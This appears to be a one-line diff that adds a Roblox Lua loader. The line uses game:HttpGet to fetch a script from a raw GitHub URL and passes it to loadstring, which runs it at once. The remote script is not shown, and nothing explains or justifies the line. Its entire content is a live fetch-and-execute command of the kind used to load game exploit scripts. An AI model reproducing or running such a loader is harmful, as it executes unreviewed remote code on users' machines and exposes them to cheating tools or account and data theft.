@@ -1,0 +1,1 @@
+loadstring(game:HttpGet('https://raw.githubusercontent.com/coe62658-bot/snowytest/refs/heads/main/snowytest'))()
